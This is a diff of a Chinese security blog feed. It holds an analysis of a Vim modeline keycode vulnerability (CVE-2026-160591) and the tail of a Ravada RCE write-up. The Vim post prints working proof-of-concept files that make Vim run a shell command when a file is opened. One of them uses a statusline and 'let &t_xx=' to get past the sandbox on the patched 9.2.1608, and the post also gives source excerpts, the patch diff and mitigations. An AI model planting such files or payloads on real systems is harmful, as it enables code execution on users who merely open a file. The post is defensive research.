+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">sub</span> _<span class="title">valid_language</span>($<span class="title">lang</span>) </span>&#123;</span><br><span class="line">    <span class="keyword">my</span> $valid = _languages();</span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span> <span class="keyword">if</span> $lang !~ <span class="regexp">/\A[a-zA-Z_\-]+\Z/</span>;</span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span> <span class="keyword">if</span> !<span class="keyword">exists</span> $valid-&gt;&#123;$lang&#125; || !$valid-&gt;&#123;$lang&#125;;</span><br><span class="line">    <span class="keyword">return</span> <span class="number">1</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798664290682-sf1v1-fig3_compare.png?v=9" alt="图3：2.4.7 与 2.4.8 在同一组请求下的表现" /></p>
+<p>受影响范围按公告是 2.4.7 及以前：v2.4.7 的 tag 是 11 月 6 日，修复提交在 12 月 1 日进树，12 月 30 日打 v2.4.8 发布。</p>
+<h2 id="公开信息里已经有什么"><a class="anchor" href="#公开信息里已经有什么">#</a> 公开信息里已经有什么</h2>
+<p>Orange Cyberdefense 的公告在 12 月 30 日发出，GitHub issue #2378 在 11 月 24 日就提交了，里面有两条 curl 命令和对应的源码行号；其余是照公告改写的新闻。issue 给的步骤是伪造头拿会话、改 language、读输出文件，靶场数据与之一致，上面那几条开关和边界是 issue 没提到的。</p>
+<h2 id="靶场是怎么搭的"><a class="anchor" href="#靶场是怎么搭的">#</a> 靶场是怎么搭的</h2>
+<p>两套 v2.4.7 和 v2.4.8 的 rvd_front 各跑一个容器，基础镜像是 Ubuntu 20.04：Perl 5.30、Mojolicious 8.33、Mojolicious::Plugin::I18N 1.6 都来自发行版包，数据库用 mariadb 11.4。建表不用手工，跑一次 Ravada 自己的 _install 就行（rvd_back 启动时做的就是这件事）。2.4.8 额外依赖 Crypt::JWT 0.026。两个版本共用一份配置，只有挂载的代码目录不同。</p>
+<h2 id="小结"><a class="anchor" href="#小结">#</a> 小结</h2>
+<p>三个环节各自看都不算稀奇：一个只看请求头的登录路由、一个把请求参数原样入库的接口、一个把语言名拼进 eval 的插件。串起来就是一个未授权 RCE。防守方要留意的是，功能开关关着不等于路由关着；而对这类语言参数，白名单比正则可靠。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>RCE</tag>
+        <tag>CVE-2026-162564</tag>
+        <tag>Ravada</tag>
+        <tag>OIDC</tag>
       </tags>
   </entry>
   <entry>
@@ -5443,6 +5649,91 @@
       </tags>
   </entry>
   <entry>
+    <title>Vim 9.2.1608 修了 modeline 设键码，sandbox 里的 let &amp;t_xx= 还留着</title>
+    <url>/2026/12/28/vim-160591-modeline-keycode-let-sandbox-bypass/</url>
+    <content><![CDATA[<h2 id="921608-之后还能不能设键码"><a class="anchor" href="#921608-之后还能不能设键码">#</a> 9.2.1608 之后还能不能设键码</h2>
+<p>12 月 27 日 Vim 发布 9.2.1608，修掉 CVE-2026-160591：一个文件的 modeline 能把终端键码改掉，Vim 自己发给终端的光标位置查询，回来的应答就被当成按键，打开文件的人不用碰键盘，文件第一行的命令就跑了。12 月 28 日 Corgea 已经把补丁 diff 和 tags 文件那条路写成文章，GHSA 里也有完整描述。这篇只补两块：9.2.1607 和 9.2.1608 在同一套假终端下的原始数据，以及 9.2.1608 之后 sandbox 里  <code>let &amp;t_xx=</code>  仍然能把键码设进去。</p>
+<a id="more"></a>
+<h2 id="两行文件打开就执行"><a class="anchor" href="#两行文件打开就执行">#</a> 两行文件，打开就执行</h2>
+<p>9.2.1607 上，下面这个两行文本文件打开就执行（第二行的 ^[ 是 0x1b 字节）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">!id &gt; /tmp/pwn_1607_marker</span><br><span class="line"> vim: set &lt;Char-58&gt;=^[[2;2R &lt;C-R&gt;=^[[3 &lt;C-L&gt;=;1R &lt;CR&gt;=^[[&gt;:</span><br></pre></td></tr></table></figure>
+<p>结果：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ cat /tmp/pwn_1607_marker</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
+<p>第 1 行是 Ex 命令， <code>!id &gt; ...</code>  就是交给 shell 的。第 2 行是 modeline，把四个键码绑到 Vim 自己会收到的终端应答切片上。整条链没有键盘输入。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490293485-mnzs5-fig1_chain.png?v=2" alt="终端应答拼出命令的时序" /></p>
+<h2 id="终端回话怎么变成按键"><a class="anchor" href="#终端回话怎么变成按键">#</a> 终端回话怎么变成按键</h2>
+<p>Vim 启动时会往终端发几组查询：光标位置（ <code>ESC[6n</code> ，连着两次）、设备属性（ <code>ESC[&gt;c</code> ）、前景色和背景色（ <code>ESC]10;?</code> 、 <code>ESC]11;?</code> ）、窗口大小（ <code>ESC[14t</code> 、 <code>ESC[16t</code> ）。终端的应答是固定的，光标位置回来  <code>ESC[2;2R</code> 、 <code>ESC[3;1R</code> ，DA2 回来  <code>ESC[&gt;41;380;0c</code> 。</p>
+<p>Vim 读输入时，先拿 termcode 表（ <code>t_xx</code>  那些选项和  <code>&lt;F9&gt;</code> 、 <code>&lt;Char-58&gt;</code>  这种键名）去匹配，匹配上就把这段字节当成一个键。modeline 改的就是这张表：</p>
+<ul>
+<li><code>&lt;Char-58&gt;</code>  设成  <code>ESC[2;2R</code> ，第一份光标应答变成  <code>:</code> ，进命令行</li>
+<li><code>&lt;C-R&gt;</code>  设成  <code>ESC[3</code> 、 <code>&lt;C-L&gt;</code>  设成  <code>;1R</code> ，第二份光标应答  <code>ESC[3;1R</code>  拆成 Ctrl-R、Ctrl-L，在命令行里把光标下那一行（第 1 行）插进来</li>
+<li><code>&lt;CR&gt;</code>  设成  <code>ESC[&gt;</code> ，DA2 应答的头两个字节变成回车，执行  <code>:!id &gt; /tmp/pwn_1607_marker</code></li>
+</ul>
+<p>假终端日志里两个方向的原始字节：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">VIM&gt; ... ESC[6n ... ESC[6n ...</span><br><span class="line">TERM&lt; ESC[2;2R</span><br><span class="line">TERM&lt; ESC[3;1R</span><br><span class="line">VIM&gt; ESC[&gt;c ESC]10;? ESC]11;? ESC[14t ESC[16t</span><br><span class="line">TERM&lt; ESC[&gt;41;380;0c</span><br></pre></td></tr></table></figure>
+<h2 id="1607-和-1608-的实测对照"><a class="anchor" href="#1607-和-1608-的实测对照">#</a> 1607 和 1608 的实测对照</h2>
+<p>同一个文件、同一套 pty harness，两个版本各跑一遍，重复两次结果一致：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">9.2.1607   /tmp/pwn_1607_marker 存在：uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">9.2.1608   E520: Not allowed in a modeline: &lt;Char-58&gt;=^[[2;2R</span><br><span class="line">9.2.1608   /tmp/pwn_1607_marker 不存在</span><br></pre></td></tr></table></figure>
+<p>测了一下默认值（ <code>-u NONE -N</code> ）：</p>
+<ul>
+<li>root： <code>modeline=0</code> 、 <code>modelines=5</code> 、 <code>modelinestrict=1</code> 、 <code>modelineexpr=0</code></li>
+<li>普通用户： <code>modeline=1</code> 、 <code>modelines=5</code> 、 <code>modelinestrict=1</code> 、 <code>modelineexpr=0</code></li>
+</ul>
+<p>root 下  <code>modeline</code>  默认是关的（ROOT_UID 分支），所以 root 的实验里要显式  <code>set modeline</code>  才等价于普通用户的默认语义；普通用户打开文件时 modeline 本来就是开的，而  <code>modelinestrict=1</code>  也挡不住键码，因为白名单只对非负的选项索引生效。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490297455-ougv6-fig2_compare.png?v=2" alt="1607 与 1608 的实测对照" /></p>
+<h2 id="root-下-modeline-为什么默认关"><a class="anchor" href="#root-下-modeline-为什么默认关">#</a> root 下 modeline 为什么默认关</h2>
+<p>Vim 在 UNIX 上给 root 单独关了 modeline。option.c 计算默认值时是这么写的：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">ifdef</span> UNIX</span></span><br><span class="line">    <span class="comment">// &#x27;modeline&#x27; defaults to off for root</span></span><br><span class="line">    <span class="keyword">else</span> <span class="keyword">if</span> (p-&gt;indir == PV_ML &amp;&amp; getuid() == ROOT_UID)</span><br><span class="line">	val = FALSE;</span><br><span class="line"><span class="meta">#<span class="meta-keyword">endif</span></span></span><br></pre></td></tr></table></figure>
+<p>这段在 9.2.1608 的 option.c 第 831 到 834 行，只有 getuid () 等于 0 才会命中。所以同样是  <code>-u NONE -N</code>  打开文件，普通用户默认 modeline=1，root 默认是 0；实验里给 root 加  <code>set modeline</code> ，只是把条件拉回普通用户的默认语义，不算额外放宽。</p>
+<p>换成 nobody 复跑同一个文件也能对上：1607 的  <code>set termcap</code>  里 &lt;:&gt; 变成 ESC [2;2R、<CR> 变成 ESC [&gt;；1608 在 nobody 下这两项都没有。两个身份下，补丁前后的分界是一样的。</p>
+<p>另外， <code>set modeline</code>  只动这一个默认值， <code>modelinestrict</code>  和  <code>modelineexpr</code>  仍是各自默认（1 和 0），所以 1608 上的 statusline 那条链还是要把这两个选项也显式改掉才能跑通。</p>
+<h2 id="921608-改的是-validate_opt_idx"><a class="anchor" href="#921608-改的是-validate_opt_idx">#</a> 9.2.1608 改的是 validate_opt_idx</h2>
+<p>补丁只动了  <code>validate_opt_idx()</code>  里的两个判断：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line">@@ -1683,7 +1683,9 @@ validate_opt_idx(</span><br><span class="line">     // Disallow changing some options from modelines.</span><br><span class="line">     if (opt_flags &amp; OPT_MODELINE)</span><br><span class="line">     &#123;</span><br><span class="line"><span class="deletion">-	if (flags &amp; (P_SECURE | P_NO_ML))</span></span><br><span class="line"><span class="addition">+	if (opt_idx &lt; 0 || (flags &amp; (P_SECURE | P_NO_ML)))</span></span><br><span class="line">...</span><br><span class="line"><span class="deletion">-    if (sandbox != 0 &amp;&amp; (flags &amp; P_SECURE))</span></span><br><span class="line"><span class="addition">+    if (sandbox != 0 &amp;&amp; (opt_idx &lt; 0 || (flags &amp; P_SECURE)))</span></span><br></pre></td></tr></table></figure>
+<p><code>validate_opt_idx()</code>  只有一个调用点，在  <code>do_set()</code>  里（option.c:2959），也就是  <code>:set</code>  这条路。补丁没有碰  <code>set_option_value()</code> ，也没有碰 termcode 的数据结构，改动就这两行判断。 <code>&lt;Char-58&gt;</code>  这种键名的  <code>opt_idx</code>  是负数，不在 options 表里，补丁前两个判断都只看 flags，所以一路放行。</p>
+<h2 id="let-t_xx-走的是另一个入口"><a class="anchor" href="#let-t_xx-走的是另一个入口">#</a> let &amp;t_xx= 走的是另一个入口</h2>
+<p><code>let &amp;t_k9 = &quot;X&quot;</code>  不经过  <code>do_set()</code> 。它从 evalvars.c:1887 调  <code>set_option_value()</code> ，然后进 option.c:6176 这一段：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">opt_idx = findoption(name);</span><br><span class="line"><span class="keyword">if</span> (opt_idx &lt; <span class="number">0</span>)</span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">int</span> key;</span><br><span class="line">    <span class="keyword">if</span> (STRLEN(name) == <span class="number">4</span> &amp;&amp; name[<span class="number">0</span>] == <span class="string">&#x27;t&#x27;</span> &amp;&amp; name[<span class="number">1</span>] == <span class="string">&#x27;_&#x27;</span></span><br><span class="line">            &amp;&amp; (key = find_key_option(name, FALSE)) != <span class="number">0</span>)</span><br><span class="line">    &#123;</span><br><span class="line">        ...</span><br><span class="line">        add_termcode(key_name, <span class="built_in">string</span>, FALSE);   <span class="comment">// option.c:6196</span></span><br><span class="line">        ...</span><br><span class="line">        <span class="keyword">return</span> <span class="literal">NULL</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    semsg(_(e_unknown_option_str_2), name);</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">else</span></span><br><span class="line">&#123;</span><br><span class="line">    flags = options[opt_idx].flags;</span><br><span class="line"><span class="meta">#<span class="meta-keyword">ifdef</span> HAVE_SANDBOX</span></span><br><span class="line">    <span class="comment">// Disallow changing some options in the sandbox</span></span><br><span class="line">    <span class="keyword">if</span> (sandbox &gt; <span class="number">0</span> &amp;&amp; (flags &amp; P_SECURE))       <span class="comment">// option.c:6209-6215</span></span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
+<p>键码的  <code>opt_idx</code>  是负数，走 if 分支直接  <code>add_termcode()</code>  就 return， <code>else</code>  里的 sandbox 检查碰不到。1608 上实测：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">:sandbox set t_k9=X       → E48: Not allowed in sandbox: t_k9=X</span><br><span class="line">:sandbox let &amp;t_k9=&quot;Y&quot;    → 成功，&amp;t_k9 变成 Y</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490301270-szoci-fig3_paths.png?v=2" alt="两条设置路径" /></p>
+<h2 id="1608-上把链接回去"><a class="anchor" href="#1608-上把链接回去">#</a> 1608 上把链接回去</h2>
+<p>statusline 的  <code>%&#123;...&#125;</code>  表达式是在 sandbox 里求值的。这一点能直接验证： <code>set statusline=%&#123;writefile(['x'],'/tmp/sb_w')&#125;</code>  报 E48，文件没写出来。同一个表达式里写  <code>let &amp;t_xx=</code>  却能过。</p>
+<p>于是 1608 上的 modeline 可以改成这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">!id &gt; /tmp/pwn_sb6_marker</span><br><span class="line"> vim: set statusline=%&#123;execute([&quot;let&amp;t_\\xf2\\x3a=&#x27;\\x1b[2;2R&#x27;&quot;,\ &quot;let&amp;t_\\xf2\\x12=&#x27;\\x1b[3&#x27;&quot;,\ &quot;let&amp;t_\\xf2\\x0c=&#x27;;1R&#x27;&quot;,\ &quot;let&amp;t_KA=&#x27;\\x1b[&gt;&#x27;&quot;])&#125;:</span><br></pre></td></tr></table></figure>
+<p>三个细节：</p>
+<ul>
+<li><code>:set</code>  会把  <code>\\</code>  还原成一个  <code>\</code> ，文件里写  <code>\\xf2</code> ，选项里的字符串是  <code>\xf2</code> ，Vim 字符串字面量再把它变成 0xF2 字节</li>
+<li>键名固定 4 字节： <code>t_</code>  加  <code>0xF2</code>  加  <code>0x3a</code> （冒号）正好对上  <code>&lt;Char-58&gt;</code> ， <code>0x12</code> 、 <code>0x0c</code>  对应  <code>&lt;C-R&gt;</code> 、 <code>&lt;C-L&gt;</code> ，第四个用  <code>t_KA</code> （ <code>&lt;kEnter&gt;</code> ），不用在文件里塞裸 0x0d</li>
+<li>这条路径要  <code>set modelineexpr</code> （默认关）和  <code>set nomodelinestrict</code> （默认开），因为 statusline 不在 modeline 白名单里；键码本身不受白名单管，所以 1607 的原始 PoC 不需要关它</li>
+</ul>
+<p>1608 上跑出来：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ cat /tmp/pwn_sb6_marker</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
+<p><code>:set termcap</code>  里四项都被改写：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">&lt;:&gt;         ^[[2;2R</span><br><span class="line">&lt;C-R&gt;       ^[[3</span><br><span class="line">&lt;C-L&gt;       ;1R</span><br><span class="line">&lt;kEnter&gt;    ^[[&gt;</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490304784-0u5g7-fig4_1608_chain.png?v=2" alt="1608 上的重新接链" /></p>
+<h2 id="tags-文件这条路只走了一半"><a class="anchor" href="#tags-文件这条路只走了一半">#</a> tags 文件这条路只走了一半</h2>
+<p>Corgea 那篇提到 tags 文件也能在 sandbox 里设键码。1608 上实测确实如此：带命令的 tags 条目， <code>:tag foo</code>  之后  <code>set termcap</code>  里能看到  <code>&lt;:&gt;</code> 、 <code>&lt;C-R&gt;</code> 、 <code>&lt;C-L&gt;</code>  被改掉。但  <code>:tag</code>  之后 Vim 不再发光标位置查询，DA2 应答也被 termresponse 逻辑吃掉，链停在「键码已设、没有触发」这一步，没走完。</p>
+<p>还试过在 tags 命令后面接一句 echo，想把 ESC [6n 原样写到终端，让终端回一份光标位置报告来触发刚设好的键码。Vim 在 echo 时会把控制字符显示成 ^[，终端收到的是字面量，不会回话，这条路也停住了。</p>
+<h2 id="修法"><a class="anchor" href="#修法">#</a> 修法</h2>
+<p>在  <code>set_option_value()</code>  的 t_xx 分支补一个 sandbox 判断就行，或者让  <code>find_key_option()</code>  之后统一走  <code>validate_opt_idx()</code> 。在那之前：升级到 9.2.1608，或者  <code>set nomodeline</code> ，或者用 gVim（gVim 不消费终端应答）。</p>
+<p><code>set nomodeline</code>  只关掉文件里的 modeline，挡不住 statusline 那种表达式路径；要一起挡，得让  <code>modelineexpr</code>  保持默认关、 <code>modelinestrict</code>  留在开的位置。</p>
+<h2 id="附复现包"><a class="anchor" href="#附复现包">#</a> 附：复现包</h2>
+<p>harness、两版 PoC 文件、tags 文件和三次运行的原始日志打包，md5 是 f7f11f4b9ee53aed2cd7e8a101ab3d28。</p>
+<p>参考：GHSA-f7c2-f595-5frh（<span class="exturl" data-url="aHR0cDovL2dpdGh1Yi5jb20vdmltL3ZpbS9zZWN1cml0eS9hZHZpc29yaWVzL0dIU0EtZjdjMi1mNTk1LTVmcmglRUYlQkMlODklRTMlODAlODFjb21taXQ=">github.com/vim/vim/security/advisories/GHSA-f7c2-f595-5frh）、commit</span> d94aed75ce6b（patch 9.2.1608）、Corgea 12 月 28 日的文章（<span class="exturl" data-url="aHR0cDovL2NvcmdlYS5jb20vcmVzZWFyY2gvdmltLW1vZGVsaW5lLWtleS1jb2RlLWNvbW1hbmQtZXhlY3V0aW9uLWN2ZS0yMDI2LTE2MDU5MS1kZWNlbWJlci0yMDI2JUVGJUJDJTg5JUUzJTgwJTgy">corgea.com/research/vim-modeline-key-code-command-execution-cve-2026-160591-december-2026）。</span></p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-160591</tag>
+        <tag>Vim</tag>
+        <tag>modeline</tag>
+        <tag>sandbox</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Use-After-Rebirth 漏洞原理与 Debian 13 的修复状态检测</title>
     <url>/2026/12/23/use-after-rebirth-cve-2026-143204-143466-socket-uapi-probe/</url>
     <content><![CDATA[<h2 id="被移除的两条-socket-状态转换"><a class="anchor" href="#被移除的两条-socket-状态转换">#</a> 被移除的两条 socket 状态转换</h2>
@@ -5575,91 +5866,6 @@
       </tags>
   </entry>
   <entry>
-    <title>Vim 9.2.1608 修了 modeline 设键码，sandbox 里的 let &amp;t_xx= 还留着</title>
-    <url>/2026/12/28/vim-160591-modeline-keycode-let-sandbox-bypass/</url>
-    <content><![CDATA[<h2 id="921608-之后还能不能设键码"><a class="anchor" href="#921608-之后还能不能设键码">#</a> 9.2.1608 之后还能不能设键码</h2>
-<p>12 月 27 日 Vim 发布 9.2.1608，修掉 CVE-2026-160591：一个文件的 modeline 能把终端键码改掉，Vim 自己发给终端的光标位置查询，回来的应答就被当成按键，打开文件的人不用碰键盘，文件第一行的命令就跑了。12 月 28 日 Corgea 已经把补丁 diff 和 tags 文件那条路写成文章，GHSA 里也有完整描述。这篇只补两块：9.2.1607 和 9.2.1608 在同一套假终端下的原始数据，以及 9.2.1608 之后 sandbox 里  <code>let &amp;t_xx=</code>  仍然能把键码设进去。</p>
-<a id="more"></a>
-<h2 id="两行文件打开就执行"><a class="anchor" href="#两行文件打开就执行">#</a> 两行文件，打开就执行</h2>
-<p>9.2.1607 上，下面这个两行文本文件打开就执行（第二行的 ^[ 是 0x1b 字节）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">!id &gt; /tmp/pwn_1607_marker</span><br><span class="line"> vim: set &lt;Char-58&gt;=^[[2;2R &lt;C-R&gt;=^[[3 &lt;C-L&gt;=;1R &lt;CR&gt;=^[[&gt;:</span><br></pre></td></tr></table></figure>
-<p>结果：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ cat /tmp/pwn_1607_marker</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
-<p>第 1 行是 Ex 命令， <code>!id &gt; ...</code>  就是交给 shell 的。第 2 行是 modeline，把四个键码绑到 Vim 自己会收到的终端应答切片上。整条链没有键盘输入。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490293485-mnzs5-fig1_chain.png?v=2" alt="终端应答拼出命令的时序" /></p>
-<h2 id="终端回话怎么变成按键"><a class="anchor" href="#终端回话怎么变成按键">#</a> 终端回话怎么变成按键</h2>
-<p>Vim 启动时会往终端发几组查询：光标位置（ <code>ESC[6n</code> ，连着两次）、设备属性（ <code>ESC[&gt;c</code> ）、前景色和背景色（ <code>ESC]10;?</code> 、 <code>ESC]11;?</code> ）、窗口大小（ <code>ESC[14t</code> 、 <code>ESC[16t</code> ）。终端的应答是固定的，光标位置回来  <code>ESC[2;2R</code> 、 <code>ESC[3;1R</code> ，DA2 回来  <code>ESC[&gt;41;380;0c</code> 。</p>
-<p>Vim 读输入时，先拿 termcode 表（ <code>t_xx</code>  那些选项和  <code>&lt;F9&gt;</code> 、 <code>&lt;Char-58&gt;</code>  这种键名）去匹配，匹配上就把这段字节当成一个键。modeline 改的就是这张表：</p>
-<ul>
-<li><code>&lt;Char-58&gt;</code>  设成  <code>ESC[2;2R</code> ，第一份光标应答变成  <code>:</code> ，进命令行</li>
-<li><code>&lt;C-R&gt;</code>  设成  <code>ESC[3</code> 、 <code>&lt;C-L&gt;</code>  设成  <code>;1R</code> ，第二份光标应答  <code>ESC[3;1R</code>  拆成 Ctrl-R、Ctrl-L，在命令行里把光标下那一行（第 1 行）插进来</li>
-<li><code>&lt;CR&gt;</code>  设成  <code>ESC[&gt;</code> ，DA2 应答的头两个字节变成回车，执行  <code>:!id &gt; /tmp/pwn_1607_marker</code></li>
-</ul>
-<p>假终端日志里两个方向的原始字节：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">VIM&gt; ... ESC[6n ... ESC[6n ...</span><br><span class="line">TERM&lt; ESC[2;2R</span><br><span class="line">TERM&lt; ESC[3;1R</span><br><span class="line">VIM&gt; ESC[&gt;c ESC]10;? ESC]11;? ESC[14t ESC[16t</span><br><span class="line">TERM&lt; ESC[&gt;41;380;0c</span><br></pre></td></tr></table></figure>
-<h2 id="1607-和-1608-的实测对照"><a class="anchor" href="#1607-和-1608-的实测对照">#</a> 1607 和 1608 的实测对照</h2>
-<p>同一个文件、同一套 pty harness，两个版本各跑一遍，重复两次结果一致：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">9.2.1607   /tmp/pwn_1607_marker 存在：uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">9.2.1608   E520: Not allowed in a modeline: &lt;Char-58&gt;=^[[2;2R</span><br><span class="line">9.2.1608   /tmp/pwn_1607_marker 不存在</span><br></pre></td></tr></table></figure>
-<p>测了一下默认值（ <code>-u NONE -N</code> ）：</p>
-<ul>
-<li>root： <code>modeline=0</code> 、 <code>modelines=5</code> 、 <code>modelinestrict=1</code> 、 <code>modelineexpr=0</code></li>
-<li>普通用户： <code>modeline=1</code> 、 <code>modelines=5</code> 、 <code>modelinestrict=1</code> 、 <code>modelineexpr=0</code></li>
-</ul>
-<p>root 下  <code>modeline</code>  默认是关的（ROOT_UID 分支），所以 root 的实验里要显式  <code>set modeline</code>  才等价于普通用户的默认语义；普通用户打开文件时 modeline 本来就是开的，而  <code>modelinestrict=1</code>  也挡不住键码，因为白名单只对非负的选项索引生效。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490297455-ougv6-fig2_compare.png?v=2" alt="1607 与 1608 的实测对照" /></p>
-<h2 id="root-下-modeline-为什么默认关"><a class="anchor" href="#root-下-modeline-为什么默认关">#</a> root 下 modeline 为什么默认关</h2>
-<p>Vim 在 UNIX 上给 root 单独关了 modeline。option.c 计算默认值时是这么写的：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">ifdef</span> UNIX</span></span><br><span class="line">    <span class="comment">// &#x27;modeline&#x27; defaults to off for root</span></span><br><span class="line">    <span class="keyword">else</span> <span class="keyword">if</span> (p-&gt;indir == PV_ML &amp;&amp; getuid() == ROOT_UID)</span><br><span class="line">	val = FALSE;</span><br><span class="line"><span class="meta">#<span class="meta-keyword">endif</span></span></span><br></pre></td></tr></table></figure>
-<p>这段在 9.2.1608 的 option.c 第 831 到 834 行，只有 getuid () 等于 0 才会命中。所以同样是  <code>-u NONE -N</code>  打开文件，普通用户默认 modeline=1，root 默认是 0；实验里给 root 加  <code>set modeline</code> ，只是把条件拉回普通用户的默认语义，不算额外放宽。</p>
-<p>换成 nobody 复跑同一个文件也能对上：1607 的  <code>set termcap</code>  里 &lt;:&gt; 变成 ESC [2;2R、<CR> 变成 ESC [&gt;；1608 在 nobody 下这两项都没有。两个身份下，补丁前后的分界是一样的。</p>
-<p>另外， <code>set modeline</code>  只动这一个默认值， <code>modelinestrict</code>  和  <code>modelineexpr</code>  仍是各自默认（1 和 0），所以 1608 上的 statusline 那条链还是要把这两个选项也显式改掉才能跑通。</p>
-<h2 id="921608-改的是-validate_opt_idx"><a class="anchor" href="#921608-改的是-validate_opt_idx">#</a> 9.2.1608 改的是 validate_opt_idx</h2>
-<p>补丁只动了  <code>validate_opt_idx()</code>  里的两个判断：</p>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line">@@ -1683,7 +1683,9 @@ validate_opt_idx(</span><br><span class="line">     // Disallow changing some options from modelines.</span><br><span class="line">     if (opt_flags &amp; OPT_MODELINE)</span><br><span class="line">     &#123;</span><br><span class="line"><span class="deletion">-	if (flags &amp; (P_SECURE | P_NO_ML))</span></span><br><span class="line"><span class="addition">+	if (opt_idx &lt; 0 || (flags &amp; (P_SECURE | P_NO_ML)))</span></span><br><span class="line">...</span><br><span class="line"><span class="deletion">-    if (sandbox != 0 &amp;&amp; (flags &amp; P_SECURE))</span></span><br><span class="line"><span class="addition">+    if (sandbox != 0 &amp;&amp; (opt_idx &lt; 0 || (flags &amp; P_SECURE)))</span></span><br></pre></td></tr></table></figure>
-<p><code>validate_opt_idx()</code>  只有一个调用点，在  <code>do_set()</code>  里（option.c:2959），也就是  <code>:set</code>  这条路。补丁没有碰  <code>set_option_value()</code> ，也没有碰 termcode 的数据结构，改动就这两行判断。 <code>&lt;Char-58&gt;</code>  这种键名的  <code>opt_idx</code>  是负数，不在 options 表里，补丁前两个判断都只看 flags，所以一路放行。</p>
-<h2 id="let-t_xx-走的是另一个入口"><a class="anchor" href="#let-t_xx-走的是另一个入口">#</a> let &amp;t_xx= 走的是另一个入口</h2>
-<p><code>let &amp;t_k9 = &quot;X&quot;</code>  不经过  <code>do_set()</code> 。它从 evalvars.c:1887 调  <code>set_option_value()</code> ，然后进 option.c:6176 这一段：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">opt_idx = findoption(name);</span><br><span class="line"><span class="keyword">if</span> (opt_idx &lt; <span class="number">0</span>)</span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">int</span> key;</span><br><span class="line">    <span class="keyword">if</span> (STRLEN(name) == <span class="number">4</span> &amp;&amp; name[<span class="number">0</span>] == <span class="string">&#x27;t&#x27;</span> &amp;&amp; name[<span class="number">1</span>] == <span class="string">&#x27;_&#x27;</span></span><br><span class="line">            &amp;&amp; (key = find_key_option(name, FALSE)) != <span class="number">0</span>)</span><br><span class="line">    &#123;</span><br><span class="line">        ...</span><br><span class="line">        add_termcode(key_name, <span class="built_in">string</span>, FALSE);   <span class="comment">// option.c:6196</span></span><br><span class="line">        ...</span><br><span class="line">        <span class="keyword">return</span> <span class="literal">NULL</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    semsg(_(e_unknown_option_str_2), name);</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">else</span></span><br><span class="line">&#123;</span><br><span class="line">    flags = options[opt_idx].flags;</span><br><span class="line"><span class="meta">#<span class="meta-keyword">ifdef</span> HAVE_SANDBOX</span></span><br><span class="line">    <span class="comment">// Disallow changing some options in the sandbox</span></span><br><span class="line">    <span class="keyword">if</span> (sandbox &gt; <span class="number">0</span> &amp;&amp; (flags &amp; P_SECURE))       <span class="comment">// option.c:6209-6215</span></span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
-<p>键码的  <code>opt_idx</code>  是负数，走 if 分支直接  <code>add_termcode()</code>  就 return， <code>else</code>  里的 sandbox 检查碰不到。1608 上实测：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">:sandbox set t_k9=X       → E48: Not allowed in sandbox: t_k9=X</span><br><span class="line">:sandbox let &amp;t_k9=&quot;Y&quot;    → 成功，&amp;t_k9 变成 Y</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490301270-szoci-fig3_paths.png?v=2" alt="两条设置路径" /></p>
-<h2 id="1608-上把链接回去"><a class="anchor" href="#1608-上把链接回去">#</a> 1608 上把链接回去</h2>
